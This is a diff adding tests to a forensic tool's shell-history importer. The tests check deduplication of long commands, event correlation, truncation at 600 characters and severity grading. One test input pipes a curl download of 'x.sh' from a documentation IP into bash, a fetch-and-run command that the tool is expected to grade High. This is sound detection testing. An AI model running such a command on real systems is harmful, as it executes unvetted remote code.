@@ -5,6 +5,9 @@ import {
   parseShellHistoryFile,
   userFromHistoryFilename,
 } from "../../src/analysis/bashHistoryImport.js";
+import { correlateEvents } from "../../src/analysis/correlate.js";
+import type { SiemEvent } from "../../src/analysis/siemImport.js";
+import type { ForensicEvent } from "../../src/analysis/stateTypes.js";
 
 // bash with HISTTIMEFORMAT (a `#<epoch>` line before each command).
 const BASH_TS = `#1715688062
@@ -228,6 +231,61 @@ describe("parseShellHistoryFile — PowerShell console history", () => {
       "cd /srv/app/add",
     ])
       expect(grade(line).severity, line).toBe("Info");
+  });
+});
+
+// #4221: the import compared the first 400 characters and showed the first 600.
+describe("parseShellHistoryFile — long commands that differ only near the end (#4221)", () => {
+  const rows = (...commands: string[]) =>
+    parseShellHistoryFile(commands.map((c) => `#1715688062\n${c}`).join("\n"), { user: "user1" }).events;
+  const stored = (events: SiemEvent[], prefix: string): ForensicEvent[] =>
+    events.map((e, i) => ({
+      ...e,
+      id: `${prefix}e${i + 1}`,
+      mitreTechniques: e.mitreTechniques ?? [],
+      relatedFindingIds: [],
+      sourceScreenshots: [],
+    }));
+  const fetch = (header: number, end: string) =>
+    `curl -H 'X-Example: ${"part ".repeat(header / 5)}' http://192.0.2.10/${end}`;
+
+  it.each([450, 800])("gives two pages behind a header of %i characters two rows", (header) => {
+    const commands = [fetch(header, "one.html"), fetch(header, "two.html")];
+    const events = rows(...commands);
+    expect(events).toHaveLength(2);
+    for (const c of commands)
+      expect(events.filter((e) => `${e.description}\n${e.commandLine ?? ""}`.includes(c))).toHaveLength(1);
+    const once = correlateEvents(stored(events, "a"));
+    expect(once).toHaveLength(2);
+    expect(correlateEvents([...once, ...stored(rows(...commands), "b")])).toHaveLength(2);
+  });
+
+  it("keeps the grade of each command: a plain fetch is not High because another is piped to a shell", () => {
+    const commands = [fetch(800, "x.sh"), `${fetch(800, "x.sh")} | bash`];
+    const alone = commands.map((c) => rows(c)[0].severity);
+    expect(alone[1]).toBe("High");
+    expect(alone[0]).not.toBe("High");
+    expect(
+      rows(...commands)
+        .map((e) => e.severity)
+        .sort(),
+    ).toEqual([...alone].sort());
+  });
+
+  it("counts the same long command on one row", () => {
+    expect(rows(fetch(800, "one.html"), fetch(800, "one.html"))).toMatchObject([{ count: 2 }]);
+  });
+
+  it("shows a row of 600 characters whole, and a mark at the end of a longer one", () => {
+    const start = "Shell command [user1]: ";
+    const command = (length: number) => "ls /srv/".padEnd(length - start.length, "x");
+    const [fits] = rows(command(600));
+    expect(fits.description).toBe(start + command(600));
+    expect(fits).not.toHaveProperty("commandLine");
+    const [long] = rows(command(601));
+    expect(long.description).toMatch(/x#[0-9a-f]{16}$/);
+    expect(long.description).toHaveLength(600);
+    expect(long.commandLine).toBe(command(601));
   });
 });
 
